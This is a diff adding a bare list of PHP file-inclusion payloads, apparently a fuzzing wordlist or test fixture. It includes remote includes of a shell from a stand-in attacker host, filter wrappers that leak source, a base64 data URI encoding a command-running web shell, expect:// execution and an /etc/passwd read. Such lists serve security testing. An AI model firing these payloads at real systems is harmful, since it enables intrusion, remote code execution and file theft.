@@ -1,0 +1,25 @@
+http://evil.example/shell.txt
+http://evil.example/shell.txt?
+http://evil.example/shell.php
+https://evil.example/shell.txt%00
+http://evil.example/shell.txt%3F
+//evil.example/shell.txt
+\\evil.example\share\shell.php
+ftp://evil.example/shell.txt
+php://input
+php://filter/convert.base64-encode/resource=index.php
+php://filter/read=string.rot13/resource=index.php
+php://filter/convert.iconv.utf-8.utf-16/resource=index.php
+pHp://FilTer/convert.base64-encode/resource=index.php
+php://fd/3
+data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7ID8+
+data://text/plain,<?php phpinfo(); ?>
+expect://id
+expect://ls
+phar://./uploads/avatar.jpg/shell.php
+zip://./uploads/archive.zip%23shell.php
+compress.zlib://file:///etc/passwd
+glob:///var/www/*
+http://evil.example/shell.txt%253F
+https:%2F%2Fevil.example%2Fshell.txt
+hTtP://evil.example/shell.txt
